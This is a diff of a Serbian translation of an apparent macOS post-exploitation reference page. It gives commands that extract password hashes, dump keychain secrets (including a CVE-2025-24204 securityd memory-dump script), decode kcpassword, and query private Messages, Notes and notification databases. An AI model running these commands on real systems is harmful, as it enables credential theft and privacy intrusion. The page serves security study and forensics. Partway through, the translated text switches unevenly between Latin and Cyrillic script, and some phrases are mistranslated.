@@ -1,32 +1,32 @@
-# Osetljive lokacije i zanimljivi demoni za macOS
+# <span class="translation-source-anchor" id="macos-sensitive-locations--interesting-daemons"></span>macOS: osetljive lokacije i zanimljivi demoni
 
 {{#include ../../../banners/hacktricks-training.md}}
 
 
-## Lozinke
+## <span class="translation-source-anchor" id="passwords"></span>Lozinke
 
-### Shadow lozinke
+### <span class="translation-source-anchor" id="shadow-passwords"></span>Senčene lozinke
 
-Shadow lozinka se čuva zajedno sa konfiguracijom korisnika u plist datotekama koje se nalaze u **`/var/db/dslocal/nodes/Default/users/`**.\
-Sledeći oneliner može da se koristi za izlistavanje **svih informacija o korisnicima** (uključujući informacije o hash-u):
+Senčena lozinka se čuva u konfiguraciji korisnika u plist datotekama koje se nalaze u **`/var/db/dslocal/nodes/Default/users/`**.\
+Sledeća jednolinijska komanda može se koristiti za ispis **svih informacija o korisnicima** (uključujući podatke o hešu):
 
 ```bash
 for l in /var/db/dslocal/nodes/Default/users/*; do if [ -r "$l" ];then echo "$l"; defaults read "$l"; fi; done
 ```
 
-[**Skripte poput ove**](https://gist.github.com/teddziuba/3ff08bdda120d1f7822f3baf52e606c2) ili [**ove**](https://github.com/octomagon/davegrohl.git) mogu da se koriste za transformaciju hash-a u **hashcat** **format**.
+[**Skripte poput ove**](https://gist.github.com/teddziuba/3ff08bdda120d1f7822f3baf52e606c2) ili [**ove**](https://github.com/octomagon/davegrohl.git) mogu se koristiti za transformisanje heša u **hashcat** **format**.
 
-Alternativni one-liner koji će izvući pristupne podatke svih naloga koji nisu servisni, u hashcat formatu `-m 7100` (macOS PBKDF2-SHA512):
+Alternativna jednolinijska komanda ispisuje akreditive svih naloga koji nisu servisni u hashcat formatu `-m 7100` (macOS PBKDF2-SHA512):
 
 ```bash
 sudo bash -c 'for i in $(find /var/db/dslocal/nodes/Default/users -type f -regex "[^_]*"); do plutil -extract name.0 raw $i | awk "{printf \$0\":\$ml\$\"}"; for j in {iterations,salt,entropy}; do l=$(k=$(plutil -extract ShadowHashData.0 raw $i) && base64 -d <<< $k | plutil -extract SALTED-SHA512-PBKDF2.$j raw -); if [[ $j == iterations ]]; then echo -n $l; else base64 -d <<< $l | xxd -p -c 0 | awk "{printf \"$\"\$0}"; fi; done; echo ""; done'
 ```
 
-Još jedan način da pribavite `ShadowHashData` korisnika jeste pomoću `dscl`: `` sudo dscl . -read /Users/`whoami` ShadowHashData ``
+Još jedan način da se dobije `ShadowHashData` korisnika jeste pomoću `dscl`: `` sudo dscl . -read /Users/`whoami` ShadowHashData ``
 
-#### Konvertovanje kopiranog ShadowHashData na Linuxu
+#### <span class="translation-source-anchor" id="convert-copied-shadowhashdata-on-linux"></span>Konvertovanje kopiranog ShadowHashData na Linuxu
 
-Ako je atribut kopiran na Linux cracking host, sačuvajte **samo njegove heksadecimalne bajtove** (ne i oznaku `ShadowHashData:`) u datoteku `shadowhash.hex`. Na Ubuntu-u, `libplist-utils` konvertuje dekodirani binarni plist u čitljiv XML bez macOS `plutil`.<sup>[[5]](#references)</sup>
+Ako je atribut kopiran na Linux računar za razbijanje lozinki, sačuvajte **samo njegove heksadecimalne bajtove** (ne i oznaku `ShadowHashData:`) u datoteku `shadowhash.hex`. Na Ubuntu-u, `libplist-utils` konvertuje dekodirani binarni plist u čitljiv XML bez macOS alata `plutil`.<sup>[[5]](#references)</sup>
 
 ```bash
 sudo apt install libplist-utils
@@ -34,7 +34,7 @@ xxd -r -p shadowhash.hex > shadowhash.bplist
 plistutil -i shadowhash.bplist -o shadowhash.xml -f xml1
 ```
 
-U XML-u koristite `iterations` i base64 vrednosti `salt` i `entropy` iz **`SALTED-SHA512-PBKDF2`**, a ne zasebni SRP verifier. Postavite `salt_b64` i `entropy_b64` na sadržaje odgovarajućih XML elemenata `<data>`. Dekodirajte ih u hex i formirajte jedan red u obliku `$ml$<iterations>$<salt_hex>$<entropy_hex>` za Hashcat mode `7100`. Ovo je offline pogađanje nakon pribavljanja hash-a uz privilegije, a ne metod za početni pristup ili eskalaciju privilegija.<sup>[[5]](#references)[[6]](#references)</sup>
+U XML-u koristite `iterations` i base64 vrednosti za `salt` i `entropy` iz **`SALTED-SHA512-PBKDF2`**, a ne zasebni SRP verifikator. Podesite `salt_b64` i `entropy_b64` na odgovarajući sadržaj iz XML-a `<data>`. Dekodirajte ih u heksadecimalni oblik i sastavite jedan red kao `$ml$<iterations>$<salt_hex>$<entropy_hex>` za Hashcat režim `7100`. Ovo je pogađanje van mreže nakon pribavljanja heša sa privilegovanim pristupom, a ne metoda za početni pristup ili eskalaciju privilegija.<sup>[[5]](#references)[[6]](#references)</sup>
 
 ```bash
 printf '%s' "$salt_b64" | base64 -d | xxd -p -c 2000
@@ -43,11 +43,11 @@ printf '%s' "$entropy_b64" | base64 -d | xxd -p -c 2000
 
 ### /etc/master.passwd
 
-Ova datoteka se **koristi samo** kada sistem radi u **single-user mode** (što se ne dešava često).
+Ova datoteka se **koristi samo** kada je sistemski ID pokrenut u **jednokorisničkom režimu** (dakle, ne baš često).
 
-### Ispis Keychain-a
+### <span class="translation-source-anchor" id="keychain-dump"></span>Ispis sadržaja ključa
 
-Imajte na umu da će se prilikom korišćenja binarne datoteke `security` za **ispis dekriptovanih lozinki** prikazati nekoliko upita kojima se od korisnika traži da dozvoli ovu operaciju.
+Imajte na umu da će, pri korišćenju binarne datoteke security za **ispis dešifrovanih lozinki**, od korisnika biti zatraženo da odobri ovu radnju.
 
 ```bash
 #security
@@ -58,54 +58,54 @@ security dump-keychain | grep -A 5 "keychain" | grep -v "version" #List keychain
 security dump-keychain -d #Dump all the info, included secrets (the user will be asked for his password, even if root)
 ```
 
-Na savremenom macOS-u najzanimljivija skladišta su obično **`~/Library/Keychains/login.keychain-db`** i **`/Library/Keychains/System.keychain`**. To su datoteke zasnovane na SQLite-u, ali pristup otvorenom tekstu i dalje posreduje **`securityd`**: krađa sirove baze podataka uglavnom vam daje metapodatke i šifrovane blobove, osim ako ne pribavite i korisničku lozinku, `SystemKey` ili glavni ključ koji se nalazi u memoriji.<sup>[[2]](#references)</sup>
+U novijim verzijama macOS-a najzanimljivije lokacije za čuvanje podataka su obično **`~/Library/Keychains/login.keychain-db`** i **`/Library/Keychains/System.keychain`**. To su datoteke zasnovane na SQLite-u, ali pristup običnom tekstu i dalje posreduje **`securityd`**: krađom sirove baze podataka uglavnom se dobijaju metapodaci i šifrovani blokovi podataka, osim ako ne pribavite i korisničku lozinku, `SystemKey` ili glavni ključ iz memorije.<sup>[[2]](#references)</sup>
 
 ### [Keychaindump](https://github.com/juuso/keychaindump)
 
 > [!CAUTION]
-> Prema ovom komentaru [juuso/keychaindump#10 (comment)](https://github.com/juuso/keychaindump/issues/10#issuecomment-751218760), izgleda da ovi alati više ne rade u Big Sur-u.
+> Na osnovu ovog komentara [juuso/keychaindump#10 (comment)](https://github.com/juuso/keychaindump/issues/10#issuecomment-751218760), izgleda da ovi alati više ne rade u Big Sur-u.
 
-### Pregled alata Keychaindump
+### <span class="translation-source-anchor" id="keychaindump-overview"></span>Pregled alata Keychaindump
 
-Razvijen je alat pod nazivom **keychaindump** za izvlačenje lozinki iz macOS keychain-a, ali ima ograničenja na novijim verzijama macOS-a, poput Big Sur-a, kao što je navedeno u [diskusiji](https://github.com/juuso/keychaindump/issues/10#issuecomment-751218760). Za upotrebu alata **keychaindump**, napadač mora da dobije pristup i eskalira privilegije do nivoa **root**. Alat iskorišćava činjenicu da se keychain podrazumevano otključava kada se korisnik prijavi, radi lakšeg korišćenja, što aplikacijama omogućava pristup bez ponovnog traženja korisničke lozinke. Međutim, ako korisnik podesi da se keychain zaključava nakon svake upotrebe, **keychaindump** postaje neefikasan.
+Razvijen je alat pod nazivom **keychaindump** za izdvajanje lozinki iz macOS privezaka ključeva, ali ima ograničenja u novijim verzijama macOS-a, poput Big Sur-a, kao što je navedeno u [raspravi](https://github.com/juuso/keychaindump/issues/10#issuecomment-751218760). Za upotrebu alata **keychaindump** , napadač mora da dobije pristup i eskalira privilegije do nivoa **root**. Алат користи чињеницу да је привезак кључева подразумевано откључан након пријављивања корисника, ради лакшег коришћења, што апликацијама омогућава приступ без поновног уношења корисничке лозинке. Међутим, ако корисник одлучи да закључава привезак кључева након сваке употребе, **keychaindump** постаје неефикасан.
 
-Alat **Keychaindump** cilja određeni proces pod nazivom **securityd**, koji Apple opisuje kao daemon za autorizaciju i kriptografske operacije, ključan za pristup keychain-u. Proces izvlačenja podataka obuhvata pronalaženje **glavnog ključa** izvedenog iz korisničke lozinke za prijavu. Taj ključ je neophodan za čitanje datoteke keychain-a. Da bi pronašao **glavni ključ**, **keychaindump** skenira memorijski heap procesa **securityd** pomoću komande `vmmap`, tražeći moguće ključeve u oblastima označenim kao `MALLOC_TINY`. Za pregled ovih memorijskih lokacija koristi se sledeća komanda:
+**Keychaindump** функционише тако што циља одређени процес под називом **securityd**, који Apple описује као демон за ауторизацију и криптографске операције, неопходан за приступ привеску кључева. Процес издвајања обухвата проналажење **главног кључа** изведеног из корисничке лозинке за пријављивање. Овај кључ је неопходан за читање датотеке привеска кључева. Да би пронашао **главни кључ**, **keychaindump** скенира меморијски хип процеса **securityd** помоћу команде `vmmap`, тражећи могуће кључеве у областима означеним са `MALLOC_TINY`. За преглед ових меморијских локација користи се следећа команда:
 
 ```bash
 sudo vmmap <securityd PID> | grep MALLOC_TINY
 ```
 
-Nakon identifikovanja potencijalnih master ključeva, **keychaindump** pretražuje heap memoriju u potrazi za određenim obrascem (`0x0000000000000018`) koji ukazuje na kandidata za master ključ. Za korišćenje ovog ključa potrebni su dodatni koraci, uključujući deobfuskaciju, kao što je opisano u izvornom kodu alata **keychaindump**. Analitičari koji se bave ovom oblašću treba da imaju na umu da se ključni podaci za dešifrovanje keychain-a čuvaju u memoriji procesa **securityd**. Primer komande za pokretanje alata **keychaindump**:
+Након проналажења могућих главних кључева, **keychaindump** претражује хипове у потрази за одређеним обрасцем (`0x0000000000000018`) који указује на могућег кандидата за главни кључ. Да би се овај кључ употребио, потребни су додатни кораци, укључујући уклањање обфускације, као што је наведено у изворном коду алата **keychaindump**. Аналитичари који се баве овом темом треба да имају на уму да се кључни подаци за дешифровање привеска кључева чувају у меморији процеса **securityd** . Пример команде за покретање алата **keychaindump** :
 
 ```bash
 sudo ./keychaindump
 ```
 
-### chainbreaker
+### <span class="translation-source-anchor" id="chainbreaker"></span>razbijač lanca
 
-[**Chainbreaker**](https://github.com/n0fate/chainbreaker) može da izdvoji sledeće vrste podataka iz macOS keychain-a na forenzički ispravan način:
+[**Chainbreaker**](https://github.com/n0fate/chainbreaker) може да издвоји следеће врсте информација из привеска кључева система macOS на форензички поуздан начин:
 
-- Heširanu lozinku za Keychain, pogodnu za razbijanje pomoću [hashcat](https://hashcat.net/hashcat/) ili [John the Ripper](https://www.openwall.com/john/)
-- Internet lozinke
-- Generičke lozinke
-- Privatne ključeve
-- Javne ključeve
-- X509 sertifikate
-- Bezbedne beleške
-- Appleshare lozinke
+- Хеширана лозинка привеска кључева, погодна за разбијање помоћу алата [hashcat](https://hashcat.net/hashcat/) или [John the Ripper](https://www.openwall.com/john/)
+- Интернет лозинке
+- Опште лозинке
+- Приватни кључеви
+- Јавни кључеви
+- X509 сертификати
+- Безбедне белешке
+- Appleshare лозинке
 
-Ako imate lozinku za otključavanje keychain-a, glavni ključ dobijen pomoću [volafox](https://github.com/n0fate/volafox) ili [volatility](https://github.com/volatilityfoundation/volatility), ili datoteku za otključavanje kao što je SystemKey, Chainbreaker će prikazati i lozinke u čistom tekstu.
+Ако су доступни лозинка за откључавање привеска кључева, главни кључ добијен помоћу алата [volafox](https://github.com/n0fate/volafox) или [volatility](https://github.com/volatilityfoundation/volatility), или датотека за откључавање као што је SystemKey, Chainbreaker ће приказати и лозинке у отвореном тексту.
 
-Bez jednog od ovih načina za otključavanje Keychain-a, Chainbreaker će prikazati sve ostale dostupne podatke.
+Без једног од ових начина за откључавање привеска кључева, Chainbreaker ће приказати све остале доступне информације.
 
-#### **Izlistavanje ključeva iz keychain-a**
+#### <span class="translation-source-anchor" id="dump-keychain-keys"></span>**Избаци кључеве привеска кључева**
 
 ```bash
 #Dump all keys of the keychain (without the passwords)
 python2.7 chainbreaker.py --dump-all /Library/Keychains/System.keychain
 ```
 
-#### **Dump ključeva iz keychain-a (sa lozinkama) pomoću SystemKey**
+#### <span class="translation-source-anchor" id="dump-keychain-keys-with-passwords-with-systemkey"></span>**Избаци кључеве привеска кључева (са лозинкама) помоћу алата SystemKey**
 
 ```bash
 # First, get the keychain decryption key
@@ -115,7 +115,7 @@ hexdump -s 8 -n 24 -e '1/1 "%.2x"' /var/db/SystemKey && echo
 python2.7 chainbreaker.py --dump-all --key 0293847570022761234562947e0bcd5bc04d196ad2345697 /Library/Keychains/System.keychain
 ```
 
-#### **Dump keychain ključeva (sa lozinkama) i cracking hash-a**
+#### <span class="translation-source-anchor" id="dump-keychain-keys-with-passwords-cracking-the-hash"></span>**Избаци кључеве привеска кључева (са лозинкама) разбијањем хеша**
 
 ```bash
 # Get the keychain hash
@@ -126,9 +126,9 @@ hashcat.exe -m 23100 --keep-guessing hashes.txt dictionary.txt
 python2.7 chainbreaker.py --dump-all --key 0293847570022761234562947e0bcd5bc04d196ad2345697 /Library/Keychains/System.keychain
 ```
 
-#### **Dump keychain ključeva (sa lozinkama) pomoću dump-a memorije**
+#### <span class="translation-source-anchor" id="dump-keychain-keys-with-passwords-with-memory-dump"></span>**Избаците кључеве из привеска (са лозинкама) помоћу снимка меморије**
 
-[Pratite ove korake](../index.html#dumping-memory-with-osxpmem) da biste napravili **dump memorije**.
+[Пратите ове кораке](../index.html#dumping-memory-with-osxpmem) да бисте направили **снимак меморије**
 
 ```bash
 #Use volafox (https://github.com/n0fate/volafox) to extract possible keychain passwords
@@ -139,20 +139,20 @@ python vol.py -i ~/Desktop/show/macosxml.mem -o keychaindump
 python2.7 chainbreaker.py --dump-all --key 0293847570022761234562947e0bcd5bc04d196ad2345697 /Library/Keychains/System.keychain
 ```
 
-#### **Dump ključeva iz keychain-a (sa lozinkama) pomoću lozinke korisnika**
+#### <span class="translation-source-anchor" id="dump-keychain-keys-with-passwords-using-users-password"></span>**Избаците кључеве из привеска (са лозинкама) помоћу корисничке лозинке**
 
-Ako znate lozinku korisnika, možete da napravite **dump i dešifrujete keychain-ove koji pripadaju tom korisniku**.
+Ако знате корисничку лозинку, можете је употребити да **избаците и дешифрујете привеске који припадају том кориснику**.
 
 ```bash
 #Prompt to ask for the password
 python2.7 chainbreaker.py --dump-all --password-prompt /Users/<username>/Library/Keychains/login.keychain-db
 ```
 
-### Keychain master key preko `gcore` entitlement-a (CVE-2025-24204)
+### <span class="translation-source-anchor" id="keychain-master-key-via-gcore-entitlement-cve-2025-24204"></span>Главни кључ привеска преко `gcore` права (CVE-2025-24204)
 
-macOS 15.0 (Sequoia) isporučen je sa `/usr/bin/gcore` koji je imao **`com.apple.system-task-ports.read`** entitlement, pa je svaki lokalni administrator (ili zlonamerna potpisana aplikacija) mogao da dump-uje memoriju bilo kog procesa čak i kada su SIP/TCC bili uključeni. Dump-ovanje procesa `securityd` otkriva **Keychain master key** u čistom tekstu i omogućava dešifrovanje datoteke `login.keychain-db` bez korisničke lozinke.<sup>[[1]](#references)</sup>
+macOS 15.0 (Sequoia) испоручен је са `/usr/bin/gcore` и правом **`com.apple.system-task-ports.read`** , па је сваки локални администратор (или злонамерна потписана апликација) могао да избаци **меморију било ког процеса чак и уз укључен SIP/TCC**. Избацивање `securityd` открива **главни кључ привеска** у читљивом облику и омогућава дешифровање датотеке `login.keychain-db` без корисничке лозинке.<sup>[[1]](#references)</sup>
 
-**Brza reprodukcija na ranjivim verzijama (15.0–15.2):**
+**Брза репродукција на рањивим верзијама (15.0–15.2):**
 
 ```bash
 sudo pgrep securityd        # usually a single PID
@@ -166,18 +166,18 @@ with open('/tmp/securityd.'+sys.argv[1],'rb') as f:
         if b'SALTED-SHA512-PBKDF2' in c: print(c.hex()); break
 PY $(pgrep securityd)
 ```
-Prosledite izdvojeni hex ključ programu Chainbreaker (`--key <hex>`) da biste dešifrovali login keychain. Apple je uklonio entitlement u **macOS 15.3+**, pa ovo funkcioniše samo na nepatchovanim Sequoia buildovima ili sistemima na kojima je zadržan ranjivi binary.
+Унесите издвојени хексадецимални кључ у Chainbreaker (`--key <hex>`) да бисте дешифровали привезак за пријаву. Apple је уклонио то право у **macOS 15.3+**, па ово функционише само на незакрпљеним верзијама Sequoia или системима на којима је остала рањива бинарна датотека.
 
 ### kcpassword
 
-Datoteka **kcpassword** čuva **korisničku lozinku za prijavu**, ali samo ako je vlasnik sistema **omogućio automatsku prijavu**. Korisnik će se zato automatski prijaviti bez unosa lozinke (što nije baš bezbedno).
+Датотека **kcpassword** садржи **корисничку лозинку за пријаву**, али само ако је власник система **омогућио аутоматско пријављивање**. Зато ће корисник бити аутоматски пријављен без захтева за унос лозинке (што није баш безбедно).
 
-Lozinka je u datoteci **`/etc/kcpassword`** XOR-ovana ključem **`0x7D 0x89 0x52 0x23 0xD2 0xBC 0xDD 0xEA 0xA3 0xB9 0x1F`**. Ako je korisnička lozinka duža od ključa, ključ će se ponovo koristiti.\
-Zbog toga se lozinka prilično lako može oporaviti, na primer pomoću skripti kao što je [**ova**](https://gist.github.com/opshope/32f65875d45215c3677d).
+Лозинка је у датотеци **`/etc/kcpassword`** ускладиштена XOR-овањем са кључем **`0x7D 0x89 0x52 0x23 0xD2 0xBC 0xDD 0xEA 0xA3 0xB9 0x1F`**. Ако је корисничка лозинка дужа од кључа, кључ ће се поново користити.\
+Због тога је лозинку прилично лако повратити, на пример помоћу скрипти као што је [**ова**](https://gist.github.com/opshope/32f65875d45215c3677d).
 
-## Zanimljive informacije u bazama podataka
+## <span class="translation-source-anchor" id="interesting-information-in-databases"></span>Занимљиве информације у базама података
 
-### Poruke
+### <span class="translation-source-anchor" id="messages"></span>Поруке
 
 ```bash
 sqlite3 $HOME/Library/Messages/chat.db .tables
@@ -187,11 +187,11 @@ sqlite3 $HOME/Library/Messages/chat.db 'select * from deleted_messages'
 sqlite3 $HOME/Suggestions/snippets.db 'select * from emailSnippets'
 ```
 
-### Obaveštenja
+### <span class="translation-source-anchor" id="notifications"></span>Обавештења
 
-Pre **Sequoia**, Notification Center bazu obično možete pronaći u **`$(getconf DARWIN_USER_DIR)/com.apple.notificationcenter/db2/db`**. U verziji **Sequoia+**, Apple ju je premestio u grupni kontejner zaštićen pomoću TCC-a **`$HOME/Library/Group Containers/group.com.apple.usernoted/db2/db`**.
+Пре **Sequoia**, складиште Центра за обавештења обично се може пронаћи у **`$(getconf DARWIN_USER_DIR)/com.apple.notificationcenter/db2/db`**. У систему **Sequoia+** Apple га је преместио у групни контејнер **`$HOME/Library/Group Containers/group.com.apple.usernoted/db2/db`** заштићен механизмом TCC.
 
-Većina zanimljivih informacija čuva se u kolonama tipa **blob**, pa ćete morati da izdvojite taj sadržaj i pretvorite ga u čitljiv oblik (`plutil -p -`, `strings` ili mali parser). Primeri za brzu trijažu:
+Већина занимљивих информација смештена је у колонама **blob** , па ћете морати да издвојите тај садржај и претворите га у читљив облик (`plutil -p -`, `strings` или мали парсер). Примери брзе провере:
 
 ```bash
 # Legacy location (older releases / affected builds)
@@ -203,13 +203,13 @@ sqlite3 "$DA/com.apple.notificationcenter/db2/db"   "select hex(data) from recor
 sqlite3 "$HOME/Library/Group Containers/group.com.apple.usernoted/db2/db"   "select app_identifier, presented, datetime(delivered_date+978307200,'unixepoch'), hex(data) from record order by delivered_date desc limit 5;"
 ```
 
-#### Nedavni problemi s privatnošću (baza podataka NotificationCenter)
+#### <span class="translation-source-anchor" id="recent-privacy-issues-notificationcenter-db"></span>Недавни проблеми са приватношћу (база података NotificationCenter)
 
-- U macOS **14.7–15.1** Apple je čuvao sadržaj banera u SQLite bazi `db2/db` bez odgovarajuće redakcije. CVE-ovi **CVE-2024-44292/44293/40838/54504** omogućavali su svakom lokalnom korisniku da pročita tekst obaveštenja drugih korisnika jednostavnim otvaranjem baze podataka (bez TCC upita).<sup>[[3]](#references)</sup>
-- Apple je ublažio ovaj problem premeštanjem baze podataka u `group.com.apple.usernoted` i zaštitio je pomoću TCC-a u novijim verzijama Sequoie, tako da je na aktuelnim sistemima obično potreban odgovarajući korisnički kontekst ili TCC bypass da bi se pristupilo podacima.<sup>[[4]](#references)</sup>
-- Na starijim uređajima kopirajte zajedno datoteke `db`, `db-wal` i `db-shm` pre ažuriranja ili ponovnog pokretanja ako želite da sačuvate artefakte.
+- У macOS-у **14.7–15.1** Apple је чувао садржај банера у SQLite бази `db2/db` без одговарајућег уклањања осетљивих података. CVE-ови **CVE-2024-44292/44293/40838/54504** омогућавали су сваком локалном кориснику да прочита текст обавештења других корисника једноставним отварањем базе (без TCC упита).<sup>[[3]](#references)</sup>
+- Apple је ублажио овај проблем премештањем базе у `group.com.apple.usernoted` и њеном заштитом механизмом TCC у новијим верзијама Sequoia, па је на актуелним системима обично потребан одговарајући кориснички контекст или заобилажење механизма TCC да би се она прочитала.<sup>[[4]](#references)</sup>
+- На застарелим крајњим уређајима копирајте датотеке `db`, `db-wal` и `db-shm` заједно пре ажурирања или поновног покретања ако желите да сачувате артефакте.
 
-### Napomene
+### <span class="translation-source-anchor" id="notes"></span>Napomene
 
 Korisničke **beleške** mogu se pronaći u `~/Library/Group Containers/group.com.apple.notes/NoteStore.sqlite`
 
@@ -220,33 +220,33 @@ sqlite3 ~/Library/Group\ Containers/group.com.apple.notes/NoteStore.sqlite .tabl
 for i in $(sqlite3 ~/Library/Group\ Containers/group.com.apple.notes/NoteStore.sqlite "select Z_PK from ZICNOTEDATA;"); do sqlite3 ~/Library/Group\ Containers/group.com.apple.notes/NoteStore.sqlite "select writefile('body1.gz.z', ZDATA) from ZICNOTEDATA where Z_PK = '$i';"; zcat body1.gz.z ; done
 ```
 
-Ako je gornja jednolinijska komanda previše bučna, izvezite `ZICNOTEDATA.ZDATA`, dekompresujte je pomoću gunzip-a i parsirajte protobuf: ovo je obično pouzdanije nego direktno pokretanje `strings` nad SQLite bazom.
+Ako je gornji jednolinijski ispis previše bučan, izvezite `ZICNOTEDATA.ZDATA`, raspakujte ga pomoću gunzip-a i obradite protobuf: to je obično pouzdanije nego direktno pokretanje komande `strings` nad SQLite bazom.
 
-### Pozadinski zadaci / Stavke za prijavu
+### <span class="translation-source-anchor" id="background-tasks--login-items"></span>Pozadinski zadaci / stavke pri prijavi
 
-Od **Ventura** verzije, stavke za prijavu koje je odobrio korisnik i nekoliko pozadinskih zadataka prate se u BTM skladištima kao što su **`~/Library/Application Support/com.apple.backgroundtaskmanagementagent/backgrounditems.btm`** i verzionisana sistemska keš memorija **`/private/var/db/com.apple.backgroundtaskmanagement/BackgroundItems-v<xx>.btm`**.
+Od sistema **Ventura**, stavke pri prijavi koje je odobrio korisnik i nekoliko pozadinskih zadataka evidentiraju se u **BTM** skladištima, kao što su **`~/Library/Application Support/com.apple.backgroundtaskmanagementagent/backgrounditems.btm`** i verzionisana sistemska keš memorija **`/private/var/db/com.apple.backgroundtaskmanagement/BackgroundItems-v<xx>.btm`**.
 
-Ove datoteke su korisne za brzo otkrivanje persistence mehanizama, pomoćnih alata i nekih pozadinskih stavki kojima upravlja MDM:
+Ove datoteke su korisne za brzo prepoznavanje mehanizama opstanka, pomoćnih alata i nekih pozadinskih stavki kojima upravlja MDM:
 
 ```bash
 plutil -p ~/Library/Application\ Support/com.apple.backgroundtaskmanagementagent/backgrounditems.btm | head -100
 sfltool dumpbtm
 ```
 
-Za persistence ugao i interne detalje BTM-a pogledajte [stranicu o lokacijama automatskog pokretanja](../../macos-auto-start-locations.md#login-items) i [beleške o Background Tasks Management-u](../macos-security-protections/README.md#background-tasks-management).
+Za informacije o mehanizmima opstanka i internoj strukturi BTM-a pogledajte [stranicu o lokacijama automatskog pokretanja](../../macos-auto-start-locations.md#login-items) i [beleške o upravljanju pozadinskim zadacima](../macos-security-protections/README.md#background-tasks-management).
 
-## Podešavanja
+## <span class="translation-source-anchor" id="preferences"></span>Podešavanja
 
-U macOS-u se podešavanja aplikacija nalaze u **`$HOME/Library/Preferences`**, a u iOS-u u `/var/mobile/Containers/Data/Application/<UUID>/Library/Preferences`.
+U aplikacijama za macOS podešavanja se nalaze u **`$HOME/Library/Preferences`** , a u iOS-u se nalaze u `/var/mobile/Containers/Data/Application/<UUID>/Library/Preferences`.
 
-U macOS-u se CLI alatka **`defaults`** može koristiti za **izmenu datoteke sa podešavanjima**.
+U macOS-u se alatka komandne linije **`defaults`** može koristiti za **izmenu datoteke podešavanja**.
 
-**`/usr/sbin/cfprefsd`** preuzima XPC servise `com.apple.cfprefsd.daemon` i `com.apple.cfprefsd.agent` i može se pozvati radi izvršavanja radnji kao što je izmena podešavanja.
+**`/usr/sbin/cfprefsd`** pruža XPC usluge `com.apple.cfprefsd.daemon` i `com.apple.cfprefsd.agent` i može se pozvati da izvrši radnje poput izmene podešavanja.
 
-## Dozvole OpenDirectory-ja permissions.plist
+## <span class="translation-source-anchor" id="opendirectory-permissionsplist"></span>OpenDirectory дозволе.plist
 
-Datoteka `/System/Library/OpenDirectory/permissions.plist` sadrži dozvole primenjene na atribute čvorova i zaštićena je SIP-om.\
-Ova datoteka dodeljuje dozvole određenim korisnicima prema UUID-u (a ne UID-u), kako bi mogli da pristupe određenim osetljivim informacijama, kao što su `ShadowHashData`, `HeimdalSRPKey` i `KerberosKeys`, između ostalih:
+Datoteka `/System/Library/OpenDirectory/permissions.plist` sadrži dozvole primenjene na atribute čvorova i zaštićena je mehanizmom SIP.\
+Ova datoteka dodeljuje dozvole određenim korisnicima na osnovu UUID-a (a ne UID-a) kako bi mogli da pristupe određenim osetljivim informacijama, kao što su `ShadowHashData`, `HeimdalSRPKey` i `KerberosKeys`, između ostalog:
 
 ```xml
 [...]
@@ -281,15 +281,15 @@ Ova datoteka dodeljuje dozvole određenim korisnicima prema UUID-u (a ne UID-u),
 [...]
 ```
 
-## Sistemska obaveštenja
+## <span class="translation-source-anchor" id="system-notifications"></span>Sistemska obaveštenja
 
-### Darwin obaveštenja
+### <span class="translation-source-anchor" id="darwin-notifications"></span>Darwin obaveštenja
 
-Glavni daemon za obaveštenja je **`/usr/sbin/notifyd`**. Da bi primali obaveštenja, klijenti moraju da se registruju preko Mach porta `com.apple.system.notification_center` (proverite ih pomoću `sudo lsmp -p <pid notifyd>`). Daemon se konfiguriše pomoću datoteke `/etc/notify.conf`.
+Glavni demon za obaveštenja je **`/usr/sbin/notifyd`**. Da bi primali obaveštenja, klijenti se moraju registrovati preko Mach porta `com.apple.system.notification_center` (proverite ih pomoću `sudo lsmp -p <pid notifyd>`). Demon se može konfigurisati datotekom `/etc/notify.conf`.
 
-Nazivi koji se koriste za obaveštenja jedinstveni su zapisi u obrnutom DNS formatu. Kada se obaveštenje pošalje na neki od njih, primiće ga klijent ili klijenti koji su naveli da mogu da ga obrade.
+Nazivi obaveštenja su jedinstveni zapisi u obrnutom DNS formatu, a kada se obaveštenje pošalje na jedan od tih naziva, primiće ga klijent ili klijenti koji su naznačili da mogu da ga obrade.
 
-Trenutni status (i sve nazive) moguće je izvući slanjem signala SIGUSR2 procesu notifyd, a zatim čitanjem generisane datoteke: `/var/run/notifyd_<pid>.status`:
+Moguće je izbaciti trenutni status (i videti sve nazive) slanjem signala SIGUSR2 procesu notifyd i čitanjem generisane datoteke: `/var/run/notifyd_<pid>.status`:
 
 ```bash
 ps -ef | grep -i notifyd
@@ -307,44 +307,44 @@ pid: 94379   memory 5   plain 0   port 0   file 0   signal 0   event 0   common 
 [...]
 ```
 
-### Distributed Notification Center
+### <span class="translation-source-anchor" id="distributed-notification-center"></span>Centar za distribuirana obaveštenja
 
-**Distributed Notification Center**, čiji je glavni binarni fajl **`/usr/sbin/distnoted`**, predstavlja još jedan način za slanje obaveštenja. Izlaže neke XPC servise i vrši određene provere kako bi pokušao da verifikuje klijente.
+**Centar za distribuirana obaveštenja** , čiji je glavni izvršni fajl **`/usr/sbin/distnoted`**, predstavlja još jedan način slanja obaveštenja. Izlaže neke XPC usluge i obavlja određene provere kako bi pokušao da verifikuje klijente.
 
-### Apple Push Notifications (APN)
+### <span class="translation-source-anchor" id="apple-push-notifications-apn"></span>Apple push obaveštenja (APN)
 
-U ovom slučaju, aplikacije mogu da se registruju za **teme**. Klijent generiše token tako što kontaktira Apple servere preko servisa **`apsd`**.\
-Zatim i pružaoci usluga generišu token i mogu da se povežu sa Apple serverima kako bi slali poruke klijentima. Te poruke lokalno prima **`apsd`**, koji prosleđuje obaveštenje aplikaciji koja ga čeka.
+U ovom slučaju, aplikacije mogu da se registruju za **teme**. Klijent će generisati token povezivanjem sa Apple-ovim serverima preko **`apsd`**.\
+Zatim će i pružaoci usluga generisati token i moći će da se povežu sa Apple serverima kako bi slali poruke klijentima. Ove poruke će lokalno primiti **`apsd`** , koji će proslediti obaveštenje aplikaciji koja ga čeka.
 
-Podešavanja se nalaze u datoteci `/Library/Preferences/com.apple.apsd.plist`.
+Podešavanja se nalaze u `/Library/Preferences/com.apple.apsd.plist`.
 
-Lokalna baza podataka poruka nalazi se na macOS-u u `/Library/Application\ Support/ApplePushService/aps.db`, a na iOS-u u `/var/mobile/Library/ApplePushService`. Sadrži 3 tabele: `incoming_messages`, `outgoing_messages` i `channel`.
+U macOS-u postoji lokalna baza podataka poruka na lokaciji `/Library/Application\ Support/ApplePushService/aps.db`, a u iOS-u na lokaciji `/var/mobile/Library/ApplePushService`. Sadrži 3 tabele: `incoming_messages`, `outgoing_messages` i `channel`.
 
 ```bash
 sudo sqlite3 /Library/Application\ Support/ApplePushService/aps.db
 ```
 
